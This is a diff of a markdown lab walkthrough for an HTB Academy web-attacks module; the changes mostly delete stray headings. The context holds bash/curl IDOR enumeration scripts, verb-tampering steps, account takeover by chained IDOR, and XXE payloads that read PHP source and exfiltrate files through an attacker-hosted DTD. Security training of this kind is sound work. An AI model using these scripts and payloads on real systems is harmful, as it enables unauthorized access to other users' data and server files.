@@ -77,9 +77,6 @@ This is the website.
 *_Figure 1.2 — Lab execution and output verification (Page 1)_*
 
 
-
-### 'Reset'
-
 Opening notes.txt wont get us everywhere, and when attempting to select
 'Reset':
 
@@ -102,9 +99,6 @@ We get to a blank page:
 *_Figure 2.3 — Lab execution and output verification (Page 2)_*
 
 
-
-### Lets get again to the main page
-
 Maybe it means the files were deleted?
 Lets get again to the main page:
 
@@ -118,7 +112,6 @@ target resource. *
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/web-attacks/p003_02.jpg)
 *_Figure 3.2 — Lab execution and output verification (Page 3)_*
-
 
 
 ### Bypassing Security Filters
@@ -147,9 +140,6 @@ Lets try to add it again, this time with interceptor on:
 *_Figure 4.2 — Lab execution and output verification (Page 4)_*
 
 
-
-### And select 'Change request method'
-
 Now, we right click on the request
 
 And select 'Change request method':
@@ -163,9 +153,6 @@ And select 'Change request method':
 ![Figure 5.3 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/web-attacks/p005_03.jpg)
 *_Figure 5.3 — Lab execution and output verification (Page 5)_*
 
-
-
-### Lets enter 'forward and see the result
 
 The method is now POST
 *IMPORTANT! Do not change the method from get to post manually, as the
@@ -189,9 +176,6 @@ Doing the same procedure:
 *_Figure 6.2 — Lab execution and output verification (Page 6)_*
 
 
-
-### Here is the flag – lets open it
-
 Forward..
 
 Here is the flag – lets open it:
@@ -204,7 +188,6 @@ Here is the flag – lets open it:
 
 ![Figure 7.3 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/web-attacks/p007_03.jpg)
 *_Figure 7.3 — Lab execution and output verification (Page 7)_*
-
 
 
 ### Mass IDOR Enumeration
@@ -230,9 +213,6 @@ interceptor on:
 *_Figure 8.2 — Lab execution and output verification (Page 8)_*
 
 
-
-### that request
-
 We see the parameter 'uid=1' being passed in the POST request. Lets forward
 that request:
 
@@ -256,9 +236,6 @@ There are 2 methods of possible automation processes.
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/web-attacks/p009_02.png)
 *_Figure 9.2 — Lab execution and output verification (Page 9)_*
 
-
-
-### generated using the bash script
 
 Method 1: we will use burpsuite intruder (for more information about the
 burpsuite intruder you can refer to the 'Using Web Proxies' module's writeup –
@@ -285,9 +262,6 @@ And when ready, we start the attack:
 ![Figure 10.3 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/web-attacks/p010_03.png)
 *_Figure 10.3 — Lab execution and output verification (Page 10)_*
 
-
-
-### response in browser)
 
 'uid=15' response length is significantly longer than the others. The flag must
 be in there – lets show its response in the browser (right click  →  show
@@ -324,9 +298,6 @@ lets put it in a file called 'mass_check.sh' (I used nano editor for that):
 *_Figure 11.2 — Lab execution and output verification (Page 11)_*
 
 
-
-### , give it the proper permissions, and run
-
 , give it the proper permissions, and run:
 touch mass_check.sh
 nano mass_check.sh
@@ -352,7 +323,6 @@ cat flag_11dfa168ac8eb2958e38425728623c98.txt
 
 ![Figure 12.3 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/web-attacks/p012_03.jpg)
 *_Figure 12.3 — Lab execution and output verification (Page 12)_*
-
 
 
 ### Bypassing Encoded References
@@ -385,9 +355,6 @@ We can see the download request – is a get request with the parameter
 *_Figure 13.3 — Lab execution and output verification (Page 13)_*
 
 
-
-### And forward
-
 At the right side of the screenshot – there is a decode of the value, first URL
 decode, then base64 decode, to the result value of '1' .
 Lets try to change it to the encoded value of '2' , which will be after base64 then
@@ -413,9 +380,6 @@ then – putting the following bash script in it (I used nano editor):
 *_Figure 14.2 — Lab execution and output verification (Page 14)_*
 
 
-
-### Next, give it execution permission, and run it
-
 ```bash
 #!/bin/bash
 
@@ -429,7 +393,6 @@ for i in {1..20}; do
     curl -s -O -J "$url/download.php?contract=$contract"
 done
 ```
-
 
 
 Next, give it execution permission, and run it:
@@ -460,7 +423,6 @@ cat contract_98f13708210194c475687be6106a3b84.pdf
 *_Figure 16.2 — Lab execution and output verification (Page 16)_*
 
 
-
 ### IDOR in Insecure APIs
 
 > **Lab Question (Page 17)**: Try to read the details of the user with 'uid=5'. What is their 'uuid' value?
@@ -485,9 +447,6 @@ the request:
 *_Figure 17.2 — Lab execution and output verification (Page 17)_*
 
 
-
-### Now lets see the request of the profile update
-
 We can observe that we send the role 'employee' .. interesting.. lets forward:
 
 This is the GET request for the profile data, coming after the POST request from
@@ -504,9 +463,6 @@ Now lets see the request of the profile update:
 ![Figure 18.3 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/web-attacks/p018_03.jpg)
 *_Figure 18.3 — Lab execution and output verification (Page 18)_*
 
-
-
-### the burpsuite repeater
 
 We can see the value '1' on uid parameter and URL. Attempting to manually
 change them to '5' will not work due to the 'uuid' safeguard.
@@ -527,7 +483,6 @@ uuid.
 
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/web-attacks/p019_02.png)
 *_Figure 19.2 — Lab execution and output verification (Page 19)_*
-
 
 
 ### Chaining IDOR Vulnerabilities
@@ -577,9 +532,6 @@ which contains the word admin. That response will contain the admin user
 profile.
 
 
-
-### and execute
-
 We will put that script in a file called 'mass_check3', assign that execution
 permissions
 ```bash
@@ -600,9 +552,6 @@ Lets edit his profile with burpsuite:
 *_Figure 21.3 — Lab execution and output verification (Page 21)_*
 
 
-
-### Here is his profile on the browser
-
 Here is his profile on the browser:
 
 Lets change:
@@ -619,9 +568,6 @@ Lets update the profile – we will click the 'Update profile button' →
 *_Figure 22.3 — Lab execution and output verification (Page 22)_*
 
 
-
-### And forward....
-
 We make sure to change the uid and uuid (which we have from the
 mass_check.sh output)
 
@@ -631,7 +577,6 @@ It will take us to the initial edit page, with the flag down below.
 
 ![Figure 23.1 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/web-attacks/p023_01.png)
 *_Figure 23.1 — Lab execution and output verification (Page 23)_*
-
 
 
 ### Local File Disclosure
@@ -657,9 +602,6 @@ Lets fill that form and send massage, while having the burpsuite interceptor on:
 ![Figure 24.2 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/web-attacks/p024_02.png)
 *_Figure 24.2 — Lab execution and output verification (Page 24)_*
 
-
-
-### Lets test that, we will inject the following xml payload
 
 Lets send the request to a repeater, and see there the response:
 
@@ -687,9 +629,6 @@ And the email value will be '&company;'
 *_Figure 25.3 — Lab execution and output verification (Page 25)_*
 
 
-
-### * from section's guide
-
 It works. Lets try to obtain using this technique the connection.php
 <!DOCTYPE email [
 <!ENTITY company SYSTEM "php://filter/convert.base64-
@@ -713,9 +652,6 @@ injection. So normal retrieval would fail.
 *_Figure 26.2 — Lab execution and output verification (Page 26)_*
 
 
-
-### the decoder
-
 We can observe the base64 encoded output of 'connection.php' . lets take it to
 the decoder:
 
@@ -726,7 +662,6 @@ Here is the API key.
 
 ![Figure 27.2 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/web-attacks/p027_02.png)
 *_Figure 27.2 — Lab execution and output verification (Page 27)_*
-
 
 
 ### Advanced File Disclosure
@@ -773,9 +708,6 @@ And send:
 *_Figure 28.1 — Lab execution and output verification (Page 28)_*
 
 
-
-### with the '&joined;' in the email tag. And send
-
 The flag is right there in the response.
 
 Method 2: we will use Error Based XXE
@@ -796,9 +728,6 @@ with the '&joined;' in the email tag. And send:
 *_Figure 29.3 — Lab execution and output verification (Page 29)_*
 
 
-
-### Then we once again run the python server
-
 The error caused the source code display the path in the http response. We can
 ```bash
 use that. Lets put the new payload to the 'xxe.dtd'  in the pwnbox:
@@ -812,7 +741,6 @@ Then we once again run the python server:
 ```bash
 python -m http.server 8000
 ```
-
 
 
 And on the page request we put the xml payload:
@@ -837,9 +765,6 @@ And on the page request we put the xml payload:
 *_Figure 30.3 — Lab execution and output verification (Page 30)_*
 
 
-
-### And send
-
 *
 *
 
@@ -855,7 +780,6 @@ Here is the flag (marked on the response window).
 
 ![Figure 31.3 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/web-attacks/p031_03.png)
 *_Figure 31.3 — Lab execution and output verification (Page 31)_*
-
 
 
 ### Blind Data Exfiltration
@@ -896,9 +820,6 @@ Now to the request – we will put that in our content:
 *_Figure 32.3 — Lab execution and output verification (Page 32)_*
 
 
-
-### And Send
-
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE email [
@@ -928,14 +849,10 @@ base64 encoded.
 *_Figure 33.3 — Lab execution and output verification (Page 33)_*
 
 
-
-### Lets decode it
-
 Lets decode it:
 
 ![Figure 34.1 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/web-attacks/p034_01.png)
 *_Figure 34.1 — Lab execution and output verification (Page 34)_*
-
 
 
 ### Capstone: Skills Assessment
@@ -965,9 +882,6 @@ Forward  →
 *_Figure 35.2 — Lab execution and output verification (Page 35)_*
 
 
-
-### the request to a repeater and see what we get
-
 Forward  →
 
 In this page – we can observe we are directed to '/api.php/user/74' . Lets send
@@ -984,9 +898,6 @@ We get the full details of our user .
 ![Figure 36.3 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/web-attacks/p036_03.jpg)
 *_Figure 36.3 — Lab execution and output verification (Page 36)_*
 
-
-
-### is 1 to 100)
 
 Lets keep it in the repeater for now and move back to the proxy. If we move
 forward on the proxy – it will take us to the dashboard – '/profile.php':
@@ -1008,9 +919,6 @@ is 1 to 100):
 ![Figure 37.2 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/web-attacks/p037_02.jpg)
 *_Figure 37.2 — Lab execution and output verification (Page 37)_*
 
-
-
-### screenshot above) give it execution permissions and run
 
 ```bash
 #!/bin/bash
@@ -1040,9 +948,6 @@ chmod u+x mass_check4.sh
 *_Figure 38.1 — Lab execution and output verification (Page 38)_*
 
 
-
-### off)
-
 *
 *
 
@@ -1069,9 +974,6 @@ off):
 *_Figure 39.3 — Lab execution and output verification (Page 39)_*
 
 
-
-### arbitrary password, lets say 'jonsnow' – and Submit
-
 We have the options to change the password.
 Before we do that – we set the interceptor off again, and change to some
 arbitrary password, lets say 'jonsnow' – and Submit:
@@ -1088,9 +990,6 @@ well, and see what we get in the response:
 ![Figure 40.3 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/web-attacks/p040_03.jpg)
 *_Figure 40.3 — Lab execution and output verification (Page 40)_*
 
-
-
-### Lets change '74' to '52' – 'a.corrales' user
 
 We got the token of user 74 – meaning 'htb-student' token.
 Lets change '74' to '52' – 'a.corrales' user:
@@ -1112,9 +1011,6 @@ repeater, and change the method to GET (remember – right click the request
 ![Figure 41.2 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/web-attacks/p041_02.png)
 *_Figure 41.2 — Lab execution and output verification (Page 41)_*
 
-
-
-### When all is ready, lets enter 'Forward'
 
 When all is ready, lets enter 'Forward':
 
@@ -1144,9 +1040,6 @@ intercepted request to the repeater, and observe the response:
 *_Figure 43.2 — Lab execution and output verification (Page 43)_*
 
 
-
-### Lets go back to the proxy and hit 'Forward'
-
 We can see in the response line 19 – that the event addition uses xml function.
 Lets go back to the proxy and hit 'Forward':
 
@@ -1161,9 +1054,6 @@ Keeping the interceptor on, lets fill some details and Submit:
 ![Figure 44.3 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/web-attacks/p044_03.jpg)
 *_Figure 44.3 — Lab execution and output verification (Page 44)_*
 
-
-
-### repeater
 
 We can see the details of the event in the request body. Lets send that to the
 repeater:
@@ -1187,9 +1077,6 @@ And in 'name' tag – we will place:
 ![Figure 45.2 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/web-attacks/p045_02.jpg)
 *_Figure 45.2 — Lab execution and output verification (Page 45)_*
 
-
-
-### flag.php – lets decode it
 
 The marked output on the response window – that's the base64 encoded
 flag.php – lets decode it:
